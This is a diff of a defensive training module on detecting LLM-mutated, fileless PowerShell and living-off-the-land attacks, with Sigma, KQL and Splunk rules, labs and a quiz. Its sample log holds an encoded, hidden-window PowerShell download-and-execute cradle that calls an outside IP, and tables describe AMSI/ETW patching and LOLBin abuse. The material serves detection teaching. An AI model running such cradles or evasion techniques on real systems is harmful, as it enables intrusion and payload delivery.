@@ -95,24 +95,32 @@ Even for scripts with the same function, each run or deployment changes:
 | **Variable and function names** | `$msg` → `$xkqzpvra` | Hash changes; string signatures fail |
 | **Control flow** | Reordering equivalent `if`/`switch`/loop logic, inserting junk code | Structure-based signatures fail |
 | **Split strings** | Building `"Invoke-"` + `"Expression"` from pieces | Keyword searches for dangerous terms are bypassed |
-| **Encoding layers** | Several layers of Base64, character-code arrays, compression | You can't tell the content from the command line |
+| **Encoding and encryption layers** | Several layers of Base64, XOR, AES, character-code arrays or compression, unwrapped in memory only just before running | You can't tell the content from the command line or the file |
 
 As a result, **each sample has a different hash and static signature**, and static detection rules have a very short shelf life. What's new is that an LLM can do in seconds, hundreds of ways over, what used to be done by hand.
+
+**Why hashes change so easily: the avalanche effect.** Hash functions like SHA-256 are designed so that changing even one bit of input (a single space, one letter of a variable name) produces a completely different result. That's a useful property for spotting tampering — but for an attacker it means "change it a tiny bit and it's a never-before-seen file".
+
+![LLM mutation engine. An original script with fixed functionality goes through an LLM mutation engine and is rewritten on every run or release, producing three variants: random variable names plus Base64, XOR encryption plus split strings, and junk comments plus shuffled control flow. All three have different SHA-256 hashes and pass the hash blocklist, because of the avalanche effect: change one space and the hash is completely different.](figures/llm-mutation-engine.svg)
+
+!!! example "Splitting strings to dodge static rules"
+    If an analyst registers the credential-theft tool name `"Invoke-Mimikatz"` as a YARA rule or string signature, a mutation engine splits it into pieces like `"Inv" + "oke-" + "Mimi" + "katz"` and joins them only at run time. The word never appears whole in the file, so static rules miss it. But **the joined result just before execution is visible to AMSI and in 4104** (section 4.2). That's why string detections last longer when they're applied to **run-time logs**, not files.
 
 ### 2.2. LotL: attacking with legitimate tools { #lotl }
 
 A **LOLBin** isn't "a tool the attacker brought" but "a tool that was already there", so running it isn't suspicious in itself. The detection point is **who ran it, with what arguments, and under which parent**.
 
-| Tool | Legitimate use | How attackers abuse it (concept) | ATT&CK |
-|---|---|---|---|
-| `powershell.exe` | System administration automation | Running encoded commands, executing code in memory | T1059.001 |
-| `cmd.exe` | Command prompt | A stepping stone for chaining other tools | T1059.003 |
-| `wmic.exe` / WMI | Remote management and queries | Remote execution, information gathering | T1047 |
-| `certutil.exe` | Certificate management | Downloading files, Base64 decoding | T1105, T1140 |
-| `mshta.exe` | Running HTML applications | Running remote scripts | T1218.005 |
-| `rundll32.exe` | Calling DLL functions | Running malicious DLLs | T1218.011 |
-| `regsvr32.exe` | Registering DLLs | Running remote scripts or DLLs | T1218.010 |
-| `bitsadmin.exe` | Background file transfer | Downloading files, persistence | T1197 |
+| Tool | Legitimate use | How attackers abuse it (concept) | Traces to look for in logs | ATT&CK |
+|---|---|---|---|---|
+| `powershell.exe` / `pwsh.exe` | System administration automation | Running encoded commands; pulling remote scripts into memory and running them straight away | `-enc`, `-w hidden`, `IEX`, `DownloadString`, decoded code in 4104 | T1059.001 |
+| `cmd.exe` | Command prompt | A stepping stone for chaining other tools | `cmd.exe` with a document app or browser as parent | T1059.003 |
+| `wscript.exe` / `cscript.exe` | Running VBScript and JScript | Running scripts attached to emails | `.vbs`/`.js` run from the Downloads folder | T1059.005, T1059.007 |
+| `wmic.exe` / WMI (`WmiPrvSE.exe`) | Remote management and queries | Remote process creation; **fileless persistence (WMI event subscriptions)** | Scripts with `WmiPrvSE.exe` as parent; Sysmon 19–21 | T1047, T1546.003 |
+| `certutil.exe` | Certificate management | Downloading files and Base64 decoding, unrelated to its real purpose | `-urlcache`, `-split`, `-decode` arguments | T1105, T1140 |
+| `mshta.exe` | Running HTML applications (`.hta`) | Loading an HTA from an external URL and running the VBScript/JScript inside | `http(s)://` in the command line; external IP connections (Sysmon 3) | T1218.005 |
+| `rundll32.exe` | Calling DLL functions | Running malicious DLLs or scripts | DLLs in odd paths; external connections | T1218.011 |
+| `regsvr32.exe` | Registering DLLs and COM objects | Loading remote scriptlets (`.sct`) | `/i:http…`, `scrobj.dll` loaded, external connections | T1218.010 |
+| `bitsadmin.exe` | Background file transfer | Downloading files, persistence | `/transfer`, `/addfile` arguments | T1197 |
 
 !!! tip "The LOLBAS project"
     The [LOLBAS project](https://lolbas-project.github.io/) catalogues which Windows tools can be abused and how. ASD's LotL guidance also points to it. When writing detection rules, start by asking "who in our organisation uses this tool legitimately?"
@@ -131,21 +139,29 @@ Attackers sometimes try to blind the detection sensors themselves. This lesson f
 
 | Target | What they're trying to do | Traces defenders can see |
 |---|---|---|
-| **AMSI** | Interfere with handing script content to antivirus | Scripts containing AMSI-related strings in 4104 logs; EDR tampering alerts |
-| **ETW** | Cut the flow of events to security tools | A sudden **gap in logs** for particular events |
+| **AMSI** | Overwrite the scan function of `amsi.dll` in the running process's memory so it always returns "clean" (**memory patching**) | Scripts in 4104 containing strings such as `AmsiUtils`, `amsiInitFailed` or `AmsiScanBuffer`; EDR tampering alerts |
+| **ETW** | Neutralise the ETW logging functions of `ntdll.dll` in memory to cut the flow of events to security tools | A sudden **gap in logs** from a particular process; EDR sensor health alerts |
 | **Event logs** | Clear logs or stop services | Security log cleared 1102, System log cleared 104, Sysmon service state change 4, config change 16 |
 | **PowerShell downgrade** | Run under PowerShell 2.0, which lacks logging and AMSI | `EngineVersion=2` in Windows PowerShell log event 400 |
+
+!!! info "Note: loading `amsi.dll` is normal"
+    PowerShell always loads `amsi.dll` when it starts. So "PowerShell loaded `amsi.dll` (Sysmon 7)" can't be used as a detection condition. Memory patching changes a DLL that's already loaded, so it doesn't show up as a new Sysmon 7 event either. Instead, rely on **the patching code itself being recorded in 4104** (it's logged before AMSI is switched off) and on **EDR tamper detection**.
 
 !!! warning "'Nothing happening' is a signal too"
     If a PC that normally sends thousands of Sysmon events a day suddenly sends zero, it may not have gone quiet — **the sensor may have been switched off**. Monitor log volume itself.
 
 ### 2.5. Tactic and technique mapping { #attack-mapping }
 
-| Tactic | Core behaviour in this module | Typical techniques |
-|---|---|---|
-| **Execution** | Abnormal execution chaining built-in script interpreters and admin tools | T1059.001, T1059.003, T1047 |
-| **Defense Evasion** | AI code mutation, encoding/obfuscation, proxy execution through legitimate binaries, fileless, interfering with logging | T1027, T1140, T1218, T1620, T1562.001, T1562.002 |
-| **Discovery** | Collecting privileges, security product status and host information right after execution | T1033, T1518.001, T1082 |
+| Tactic | Technique ID | Technique | Behaviour in this module |
+|---|---|---|---|
+| **Execution** | `T1059.001` / `.005` | Command and Scripting Interpreter (PowerShell, Visual Basic) | Fileless command execution with PowerShell, VBScript and JScript |
+| **Execution** | `T1047` | Windows Management Instrumentation | Covert process creation and remote execution through WMI |
+| **Defense Evasion** | `T1027.010` | Obfuscated Files or Information: Command Obfuscation | LLM-driven multi-layer encoding, string splitting, control-flow obfuscation |
+| **Defense Evasion** | `T1140` | Deobfuscate/Decode Files or Information | Decoding Base64 or XOR in memory just before running; `certutil -decode` |
+| **Defense Evasion** | `T1218.005` / `.010` / `.011` | System Binary Proxy Execution (Mshta, Regsvr32, Rundll32) | Abusing signed, legitimate Windows tools as a proxy for execution |
+| **Defense Evasion** | `T1562.001` | Impair Defenses: Disable or Modify Tools | Patching AMSI and ETW functions in process memory |
+| **Defense Evasion** | `T1055` / `T1620` | Process Injection / Reflective Code Loading | Injecting code into legitimate processes (`explorer.exe`, `svchost.exe`); loading code without touching disk |
+| **Discovery** | `T1033` / `T1518.001` / `T1082` | System Owner/User, Security Software, System Information Discovery | Collecting privileges, security product status and host information right after execution |
 
 ---
 
@@ -158,10 +174,10 @@ Before you even get to detection, narrow the execution environment so attackers 
 | Control | What it does | Link to ASD baselines |
 |---|---|---|
 | **Application control** (App Control for Business, formerly WDAC; AppLocker) | Only programs and scripts on an allowlist can run | Essential Eight: application control |
-| **PowerShell Constrained Language Mode (CLM)** | With application control on, PowerShell runs in a mode that blocks dangerous features (direct .NET and Win32 API calls, etc.) | Works together with application control |
+| **PowerShell Constrained Language Mode (CLM)** | With application control on, PowerShell runs in a mode that blocks dangerous features (.NET reflection, direct Win32 API calls via P/Invoke, etc.). AMSI memory patches and fileless injection scripts need these features, so they **fail with errors at run time** | Works together with application control (switching it on with only an environment variable is easy to bypass, so enforce it through application control) |
 | **Attack surface reduction (ASR) rules** | e.g. "Block all Office applications from creating child processes", "Block execution of potentially obfuscated scripts", "Block Office applications from creating executable content" | Essential Eight: user application hardening, Office macro settings |
 | **Remove PowerShell 2.0** | Blocks downgrading to the old engine without logging or AMSI | User application hardening |
-| **Remove local admin rights** | Ordinary user accounts can't switch off security settings or logging | Essential Eight: restrict administrative privileges |
+| **Remove local admin rights** | Ordinary user accounts can't switch off security settings or logging, or use the right to access other processes' memory (`SeDebugPrivilege`) | Essential Eight: restrict administrative privileges |
 
 !!! info "ASD Essential Eight → ASD Essentials"
     In October 2026, ASD released **ASD Essentials**, the successor to the Essential Eight. During the transition, existing Essential Eight obligations still apply, and the controls above are core to both frameworks. (See [Module 1](module-1.md#essential-eight-patching).)
@@ -182,15 +198,16 @@ Rather than writing a Sysmon config from scratch, it's common to start from a pu
 
 ---
 
-## 4. Three pillars of behaviour-based detection { #behaviour-detection }
+## 4. Four pillars of behaviour-based detection { #behaviour-detection }
 
-Instead of hashes, watch **three behavioural areas that are hard to hide** no matter how much the attacker rewrites the code.
+Instead of hashes, watch **four behavioural areas that are hard to hide** no matter how much the attacker rewrites the code.
 
 | Pillar | What to look at | Why it works |
 |---|---|---|
 | **① Process lineage** | Script tools being chained from unusual parents such as document editors, browsers or services | The parent–child chain shows even when the code's shape and hash change |
 | **② Decoded script content** | The final script recorded just before it runs, after multiple layers of obfuscation are unravelled | Neutralises surface encoding and reveals the real intent |
 | **③ Memory, integrity and sensor health** | Access to other processes' memory, unsigned module loads, logging stopping | Catches fileless activity and attempts to blind visibility early |
+| **④ Script engines and LOLBins talking directly to the internet** | `mshta.exe`, `certutil.exe`, `rundll32.exe`, `regsvr32.exe` or `powershell.exe` connecting straight to a public IP | Catches the moment a second-stage payload is fetched. The code may change, but the need to fetch it doesn't |
 
 ### 4.1. Pillar ①: process lineage analysis { #process-lineage }
 
@@ -216,9 +233,11 @@ Instead of hashes, watch **three behavioural areas that are hard to hide** no ma
 | Clue | Example | What it means |
 |---|---|---|
 | Encoded execution option | `-EncodedCommand`, `-enc`, `-e` followed by long Base64 | An attempt to hide content (admin tools use it too, so don't judge on this alone) |
+| Stealth option combination | `-NoProfile` (`-nop`) + `-NonInteractive` (`-noni`) + `-WindowStyle Hidden` (`-w hidden`) + `-ExecutionPolicy Bypass` (`-ep bypass`) + `-enc` | Each one shows up in admin scripts, but **several together** is a classic stealth execution pattern |
+| Fetch-and-run remote code | `Net.WebClient`, `DownloadString`, `Invoke-WebRequest` + `IEX` | Runs code downloaded from the internet without leaving a file |
 | Decoding functions | `FromBase64String`, `[Convert]::` | Decoding again inside the script |
 | Running code built from strings | `Invoke-Expression`, `IEX`, `iex` | Running a string as code (common as the last step of obfuscation) |
-| Unusual character ratios | Repeated backticks (`` ` ``), `+`, `[char]`, mixed case | Splitting words to dodge keyword searches |
+| Unusual character ratios | Repeated backticks (`` ` ``), `^`, `+`, `$`, `%`, brackets, `[char]`, mixed case | Splitting words to dodge keyword searches. Human-written admin scripts are mostly English words and spaces, so the **special-character ratio** often separates them better than entropy does |
 | Security product queries | `Get-MpComputerStatus`, `Get-MpPreference` | Checking antivirus status (discovery) |
 
 !!! warning "Why you can't rely on entropy alone (what the lab showed)"
@@ -234,7 +253,20 @@ Instead of hashes, watch **three behavioural areas that are hard to hide** no ma
 | Sysmon **25** (ProcessTampering) | A running process's image is changed | Process hollowing and similar |
 | Sysmon **4**, **16** / Security **1102** | Sensor state and config changes / log cleared | Disabling sensors, covering tracks |
 
-### 4.4. False positive tuning principles { #fp-principles }
+### 4.4. Pillar ④: script engines and LOLBins talking directly to the internet { #lolbin-network }
+
+Most internet traffic normally comes from browsers (`chrome.exe`, `msedge.exe`) or update services. When `mshta.exe`, `certutil.exe`, `rundll32.exe` or `regsvr32.exe` **connects directly to a public IP rather than an internal update server** (Sysmon Event ID 3), that's a classic sign of fetching a second-stage payload (Stage 2 fetch).
+
+| Process | How suspicious a direct external connection is | Notes |
+|---|---|---|
+| `mshta.exe`, `regsvr32.exe` | Very high | Almost never needs to reach the internet directly in normal work |
+| `certutil.exe` | High | Has legitimate traffic such as certificate revocation list (CRL) checks, so check the destination domain |
+| `rundll32.exe` | Medium | Some legitimate components connect out, so you need a baseline |
+| `powershell.exe` | Medium | Admin scripts use the internet too, so judge it **together with the parent process and command line** |
+
+This pillar gets stronger when combined with pillars ① and ②. For example, "a `powershell.exe` started by `WINWORD.EXE` connecting to an external IP within seconds" is three signals in one chain (example ② in section 5.1).
+
+### 4.5. False positive tuning principles { #fp-principles }
 
 IT operations' deployment tools and admin scripts use the same tools. Alert on every execution and the SOC burns out fast.
 
@@ -243,7 +275,7 @@ IT operations' deployment tools and admin scripts use the same tools. Alert on e
 3. **Run admin work through a signed pipeline:** code-sign admin scripts, and you can use "unsigned script" as a strong detection condition.
 
 !!! abstract "Sections 1–4 key takeaway"
-    AI makes hashes and appearance easy to change. So **narrow what can run (application control, ASR), make it visible (Sysmon, 4104), and watch the behaviour that doesn't change** — lineage, decoded code and memory access.
+    AI makes hashes and appearance easy to change. So **narrow what can run (application control, ASR), make it visible (Sysmon, 4104), and watch the behaviour that doesn't change** — lineage, decoded code, memory access and outbound connections.
 
 ---
 
@@ -295,6 +327,58 @@ On the PC of a staff member who opened a Word document attached to an email, Wor
 
 Decode the encoded command yourself and it matches the 4104 content exactly (you can check this with the method from Lab 3-A). Tying the two logs together by **same PC + same time + process ID** is the basis of the analysis.
 
+#### Example ②: double obfuscation + second-stage payload download { #log-sample-stage2 }
+
+This time the attacker **layers string splitting on top of Base64 encoding** and tries to pull an extra script (the second-stage payload) from outside into memory and run it.
+
+```json
+[
+  {
+    "EventID": 1,
+    "UtcTime": "2026-12-11 03:45:12.401",
+    "Computer": "FIN-WS-042.corp.local",
+    "User": "CORP\\sarah.lee",
+    "ProcessId": 7720,
+    "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "ParentCommandLine": "\"WINWORD.EXE\" /n \"C:\\Users\\sarah.lee\\Downloads\\Invoice_2026.docm\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell.exe -NoP -NonI -W Hidden -Ep Bypass -Enc JABhAD0AJwBJAG4AdgAnADsAIAAkAGIAPQAnAG8AawBlAC0ARQB4AHAAJwA7ACAAJABjAD0AJwByAGUAcwBzAGkAbwBuACcAOwAgACYAKAAkAGEAKwAkAGIAKwAkAGMAKQAgACgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwADoALwAvADEAOQA4AC4ANQAxAC4AMQAwADAALgA3ADcALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQApAA=="
+  },
+  {
+    "EventID": 4104,
+    "TimeCreated": "2026-12-11T03:45:12.890Z",
+    "Computer": "FIN-WS-042.corp.local",
+    "ProcessId": 7720,
+    "ScriptBlockText": "$a='Inv'; $b='oke-Exp'; $c='ression'; &($a+$b+$c) ((New-Object Net.WebClient).DownloadString('http://198.51.100.77/stage2.ps1'))"
+  },
+  {
+    "EventID": 3,
+    "UtcTime": "2026-12-11 03:45:13.120",
+    "Computer": "FIN-WS-042.corp.local",
+    "ProcessId": 7720,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "Initiated": "true",
+    "DestinationIp": "198.51.100.77",
+    "DestinationPort": 80
+  }
+]
+```
+
+| Clue | Where | What it means |
+|---|---|---|
+| `-NoP -NonI -W Hidden -Ep Bypass -Enc` | Sysmon 1 | Five stealth options all at once (section 4.2) |
+| `$a='Inv'; $b='oke-Exp'; …` | 4104 | Another layer under the Base64: `Invoke-Expression` split up to hide it. Even so, 4104 shows **the pieces and how they're combined** |
+| `DownloadString('http://198.51.100.77/…')` | 4104 | Downloads a script from the internet and runs it without saving a file |
+| `DestinationIp 198.51.100.77:80` | Sysmon 3 | It really did connect out → **pillar ④** |
+| `ProcessId 7720` | All three logs | Same process → one incident |
+
+Once `&($a+$b+$c)` runs `Invoke-Expression`, the downloaded `stage2.ps1` content is **recorded again as its own 4104 block**. Find that block and you can see what the second-stage payload did as well.
+
+!!! info "Fixes to the original log sample"
+    - The original described Sysmon 1's `Hashes` as "a value the attacker changes every time", but this field is **the hash of the program file that ran (`powershell.exe`)**. In LotL it's a legitimate Windows file, so it's **the same every time** — what changes is the command line and script content. (The hash value in the original was also the SHA-256 of the word `test`.)
+    - The original's Base64 decoded to `IEX (…).DownloadString(…)`, which didn't match the split-string 4104 text alongside it. The example above uses the actual encoding of the 4104 content.
+    - Macros can't be stored in a `.docx`, so it's been changed to `.docm`.
+
 ### 5.2. Sigma rule ① — Office app runs a script engine or LOLBin { #sigma-office-child }
 
 ```yaml
@@ -326,6 +410,8 @@ detection:
             - '\POWERPNT.EXE'
             - '\OUTLOOK.EXE'
             - '\MSACCESS.EXE'
+            - '\AcroRd32.exe'
+            - '\Acrobat.exe'
     selection_child:
         Image|endswith:
             - '\powershell.exe'
@@ -343,7 +429,22 @@ falsepositives:
 level: high
 ```
 
-The `process_creation` category applies to both Sysmon 1 and Security 4688. Notice that the rule contains **no script content or hashes at all**. That's why it keeps detecting no matter how many times the code changes.
+The `process_creation` category applies to both Sysmon 1 and Security 4688. Notice that the rule contains **no script content or hashes at all**. That's why it keeps detecting no matter how many times the code changes. PDF readers (`AcroRd32.exe`, `Acrobat.exe`) are document apps too, so they're in the parent list.
+
+!!! tip "Keep legitimate exceptions narrow with a `filter`"
+    Where there's confirmed legitimate business activity — say, an old finance Excel macro running an internal batch file through `cmd.exe` — keep the parent and child conditions as they are and exclude **only that exact command line**. Any other arguments (`-enc`, external URLs) still raise the alert.
+
+    ```yaml
+    detection:
+        # selection_parent / selection_child: same as above
+        filter_erp_sync:
+            ParentImage|endswith: '\EXCEL.EXE'
+            Image|endswith: '\cmd.exe'
+            CommandLine|contains: 'netlogon\erp_sync.bat'
+        condition: all of selection_* and not filter_erp_sync
+    ```
+
+Browsers (`chrome.exe`, `msedge.exe`) as parents are suspicious too, but legitimate extensions and downloaded installers cause a lot of false positives, so it's better to run them as a **separate rule (medium severity)** rather than in this one.
 
 ### 5.3. Sigma rule ② — script queries security product status (4104) { #sigma-4104 }
 
@@ -380,7 +481,63 @@ level: medium
 
 On its own this rule also catches admin scripts, so it's `medium`. Correlate it: raise the severity when **rule ① fires on the same PC within a few minutes**.
 
-### 5.4. KQL (Microsoft Defender for Endpoint advanced hunting) { #kql }
+### 5.4. Sigma rule ③ — LOLBin connects directly to a public IP (Sysmon 3) { #sigma-lolbin-network }
+
+```yaml
+title: Commonly Abused Windows Binary Connecting Directly to a Public IP
+id: 4e6a1c8d-3b2f-4d7e-8a9c-1f0b2e3d4c5a
+status: experimental
+description: |
+    Detects mshta, regsvr32, rundll32 or certutil initiating outbound network
+    connections to non-private addresses, a common sign of fetching a second-stage
+    payload through a trusted Windows binary.
+references:
+    - https://attack.mitre.org/techniques/T1218/
+author: BlueTeam SOC Course
+date: 2026-12-11
+tags:
+    - attack.defense-evasion
+    - attack.t1218.005
+    - attack.t1218.010
+    - attack.t1218.011
+    - attack.command-and-control
+    - attack.t1105
+logsource:
+    category: network_connection
+    product: windows
+detection:
+    selection:
+        Initiated: 'true'
+        Image|endswith:
+            - '\mshta.exe'
+            - '\regsvr32.exe'
+            - '\rundll32.exe'
+            - '\certutil.exe'
+    filter_private:
+        DestinationIp|cidr:
+            - '10.0.0.0/8'
+            - '172.16.0.0/12'
+            - '192.168.0.0/16'
+            - '127.0.0.0/8'
+    condition: selection and not filter_private
+falsepositives:
+    - certutil checking certificate revocation lists (CRL) on public CAs
+    - Legitimate components using rundll32 to reach vendor update services
+level: medium
+```
+
+If you use Defender for Endpoint, the same condition looks like this in KQL:
+
+```kql
+DeviceNetworkEvents
+| where Timestamp > ago(1d)
+| where InitiatingProcessFileName in~ ("mshta.exe", "regsvr32.exe", "rundll32.exe", "certutil.exe")
+| where RemoteIPType == "Public"
+| project Timestamp, DeviceName, InitiatingProcessFileName, InitiatingProcessCommandLine,
+          InitiatingProcessParentFileName, RemoteIP, RemotePort, RemoteUrl
+```
+
+### 5.5. KQL (Microsoft Defender for Endpoint advanced hunting) { #kql }
 
 **① Office → script engine lineage: how many different command lines?**
 
@@ -413,27 +570,38 @@ DeviceProcessEvents
 
 The regex catches **abbreviated forms** such as `-e`, `-enc` and `-EncodedCommand`, and only when followed by 40 or more Base64 characters. PowerShell accepts shortened option names, so a rule that only looks for the word `-EncodedCommand` is easy to get around.
 
-### 5.5. Splunk SPL (Sysmon) { #spl }
+### 5.6. Splunk SPL (Sysmon) { #spl }
 
 ```spl
 index=windows source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=1
 | eval parent=lower(mvindex(split(ParentImage, "\\"), -1)),
        child=lower(mvindex(split(Image, "\\"), -1))
-| search parent IN ("winword.exe","excel.exe","powerpnt.exe","outlook.exe")
-         child IN ("powershell.exe","pwsh.exe","cmd.exe","wscript.exe","cscript.exe","mshta.exe","rundll32.exe","regsvr32.exe","certutil.exe")
-| stats count, dc(CommandLine) as distinct_cmdlines, values(host) as hosts, values(User) as users by parent, child
+| where match(parent, "^(winword|excel|powerpnt|outlook|msaccess|acrord32|acrobat)\.exe$")
+    AND match(child, "^(powershell|pwsh|cmd|wscript|cscript|mshta|rundll32|regsvr32|certutil)\.exe$")
+| eval cmd=lower(CommandLine)
+| eval obfuscation_hint=case(
+        match(cmd, "\s-e[a-z]*\s+[a-z0-9+/=]{40,}"), "encoded",
+        match(cmd, "frombase64string|invoke-expression|\biex\b|downloadstring|net\.webclient"), "decode_or_download",
+        match(cmd, "-w(indowstyle)?\s+hidden"), "hidden_window",
+        true(), "none")
+| stats count, dc(CommandLine) as distinct_cmdlines, values(obfuscation_hint) as hints,
+        values(host) as hosts, values(User) as users, latest(CommandLine) as last_cmd
+        by parent, child
 | sort - count
 ```
 
-!!! warning "Field and source names vary by environment"
-    Index, source and field names depend on which add-on or method you use to collect Sysmon. Check the real names with `| head 5` first, then adjust.
+`obfuscation_hint` isn't an alert flag — it's a label for **triage priority**. Among the lineage matches, start with the groups tagged `encoded` or `decode_or_download`.
 
-### 5.6. False positive tuning tips { #fp-tuning }
+!!! warning "Field and source names vary by environment"
+    Index, source (`XmlWinEventLog:…` or `WinEventLog:…`) and field names depend on which add-on or method you use to collect Sysmon. Check the real names with `| head 5` first, then adjust.
+
+### 5.7. False positive tuning tips { #fp-tuning }
 
 | Cause | Why it trips | How to tune |
 |---|---|---|
-| **Approved Office add-ins and macros** | Business macros legitimately run scripts | Exclude on the document or add-in path **and signature** together. Pair with a policy allowing only signed macros |
+| **Approved Office add-ins and macros, ERP integration** | e.g. an old finance or logistics Excel macro running `\\corp.local\netlogon\erp_sync.bat` through `cmd.exe` | Keep the parent/child conditions and exclude only the **exact full command line** or **signature** (see the `filter` example in 5.2). Any other arguments (`-enc`, external URLs) still raise a high-severity alert. Pair with a policy allowing only signed macros |
 | **IT management and deployment tools** (Intune, SCCM, RMM agents) | Management agents legitimately use `-EncodedCommand` | Exclude on the parent (management agent path) + service account + signature combination |
+| **certutil checking revocation lists** | Rule ③ sees `certutil.exe` connecting to a public IP | Legitimate if the destination is a known certificate authority's CRL address and there's no `-urlcache` or `-decode` argument |
 | **Health-check scripts querying Defender** | Rule ② fires every day | Exclude narrowly by server, account and script path; keep standalone alerts at low severity |
 | **Developer PCs** | Dev tools run cmd and PowerShell often | Baseline the developer group separately, but keep the Office-parent rule without exceptions |
 
@@ -607,6 +775,21 @@ cmd.exe /c powershell.exe -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB
 
 All three should print the same `LAB3-TEST: hello from the blue team lab`. The Base64 on the last line is the same value as `v3_encoded` in Lab 3-A.
 
+**Step 3-2: build and run double obfuscation (splitting + encoding) with PowerShell itself**
+
+This time, build code that splits even the command name, have PowerShell encode it to Base64, and run it in a hidden window.
+
+```powershell
+$code = '$x = "LAB3-"; $y = "TEST: double obfuscation"; &("Write-" + "Output") ($x + $y)'
+Set-Content -Path .\v4.ps1 -Value $code
+Get-FileHash .\v1.ps1, .\v4.ps1 | Format-Table Hash, Path
+
+$encoded = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($code))
+cmd.exe /c "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand $encoded"
+```
+
+The window is hidden, so it's normal to see nothing on screen. Even so, in Steps 4 and 5 you'll find `-WindowStyle Hidden -EncodedCommand` in Sysmon 1, and in 4104 **the split pieces and how they're combined**, such as `&("Write-" + "Output")`.
+
 **Step 4: check lineage in Sysmon 1**
 
 ```powershell
@@ -629,6 +812,16 @@ Get-WinEvent -LogName 'Microsoft-Windows-PowerShell/Operational' -FilterXPath '*
   Where-Object ScriptBlock -like '*LAB3*' | Format-List
 ```
 
+For a quick look at just the last five minutes, you can filter by time instead:
+
+```powershell
+Get-WinEvent -FilterHashtable @{
+    LogName   = 'Microsoft-Windows-PowerShell/Operational'
+    Id        = 4104
+    StartTime = (Get-Date).AddMinutes(-5)
+} | Select-Object TimeCreated, Message | Format-List
+```
+
 **What to check (results may vary slightly by environment)**
 
 | Observation | What you should see |
@@ -637,13 +830,14 @@ Get-WinEvent -LogName 'Microsoft-Windows-PowerShell/Operational' -FilterXPath '*
 | Sysmon 1, third run | `ParentImage` is `cmd.exe`, and `CommandLine` is unreadable Base64 |
 | 4104 | Even for the third run, the **decoded code** `Write-Output "LAB3-TEST: …"` is visible |
 | 4104 for v2 | The code split across variables shows as written → different surface strings, but the same `Write-Output` in the end |
+| Step 3-2 | Nothing appears on screen, but Sysmon 1 shows `-WindowStyle Hidden` and 4104 keeps the split pieces |
 
 !!! tip "Going further"
     Convert Sigma rule ① from section 5.2 with `sigma-cli` into a Splunk query or similar, then try a version with `cmd.exe` as the parent instead of `WINWORD.EXE` and see how it matches these lab logs.
 
 **Step 6: clean up**
 
-Revert to the snapshot, or remove Sysmon with `Sysmon64.exe -u` and delete the registry key.
+Revert to the snapshot, or remove Sysmon with `Sysmon64.exe -u` and delete the registry key and `v1.ps1`, `v2.ps1` and `v4.ps1`.
 
 ---
 
@@ -654,14 +848,15 @@ In a fileless attack, **the evidence lives in memory**. So "just reboot it" or "
 | Step | Action | In practice | Why |
 |---|---|---|---|
 | 1 | **Network isolation (leave the power on)** | Use the EDR's host isolation, or the host firewall to block everything except the management channel | Cuts internal spread and external control (C2) while preserving memory evidence |
-| 2 | **Capture volatile evidence** | Most volatile first: ① memory dump ② running processes, parent links and command lines ③ network connections ④ logon sessions ⑤ scheduled tasks and services. Use EDR live response or memory acquisition tools (WinPmem, Magnet RAM Capture, etc.) | Evidence that vanishes on reboot comes first (RFC 3227's "order of volatility") |
+| 2 | **Capture volatile evidence** | Most volatile first: ① memory dump ② running processes, parent links and command lines ③ network connections (`netstat -ano` to match connections to process IDs) ④ logon sessions ⑤ scheduled tasks and services. Use EDR live response or memory acquisition tools (WinPmem, Magnet RAM Capture, etc.) | Evidence that vanishes on reboot comes first (RFC 3227's "order of volatility") |
 | 3 | **Preserve logs** | Check the Sysmon, 4104 and 4688 events already in the SIEM, and copy the PC's event log files (.evtx) | Before the attacker clears them |
 | 4 | **Check persistence** | Run registry keys, Startup folder, scheduled tasks, new services (System log 7045), WMI event subscriptions (Sysmon 19–21), changed logging or Defender settings | Remove anything that brings it back after a reboot |
-| 5 | **Check scope** | Hunt for the same parent–child lineage, command-line pattern or attachment name on other PCs (KQL ① in section 5.4) | It may not be just one machine |
+| 5 | **Check scope** | Hunt for the same parent–child lineage, command-line pattern, attachment name or external IP on other PCs (KQL ① in section 5.5, and 5.4) | It may not be just one machine |
+| 5-2 | **Check sensor integrity** | Is the Sysmon service running, is the script block logging registry value still 1, is the EDR agent reporting normally, and are AMSI and Defender settings unchanged? | Restore with broken sensors and you won't see the next attack either |
 | 6 | **Restore from a trusted image** | Reinstall from the standard image, reset credentials (accounts that signed in on that PC), monitor closely | "Rebuilt" is more certain than "cleaned" |
 
 !!! abstract "Sections 5–7 key takeaway"
-    Tie **lineage (Sysmon 1, 4688) + decoded code (4104) + memory access (Sysmon 8, 10)** together by PC, time and process. If something's suspicious: **isolate without powering off → capture memory first → remove persistence → check scope → rebuild**.
+    Tie **lineage (Sysmon 1, 4688) + decoded code (4104) + memory access (Sysmon 8, 10) + outbound connections (Sysmon 3)** together by PC, time and process. If something's suspicious: **isolate without powering off → capture memory first → remove persistence → check scope → rebuild**.
 
 ---
 
@@ -702,6 +897,13 @@ In a fileless attack, **the evidence lives in memory**. So "just reboot it" or "
 - C) Isolate from the network (power on) → capture volatile evidence such as a memory dump, processes and network connections → preserve logs → check persistence → check scope → rebuild
 - D) Just change the user's password and keep using the PC
 
+**Q6. A Sysmon 3 log shows `regsvr32.exe` on a finance PC connecting directly to port 443 on the public IP `198.51.100.77`. What's the best call?**
+
+- A) `regsvr32.exe` is a legitimate file signed by Microsoft, so ignore it.
+- B) `regsvr32.exe` almost never reaches the internet directly in normal work, so check the same process's Sysmon 1 command line (`/i:http…`, `scrobj.dll`) and parent, and suspect a second-stage payload download.
+- C) Port 443 is HTTPS, so it's safe.
+- D) The firewall log alone is enough.
+
 ??? success "Answers and explanations (expand)"
     **Q1 answer: B**
     AI mutation can change hashes endlessly, but a document app launching a script engine, and the code decoded just before it runs, don't change.
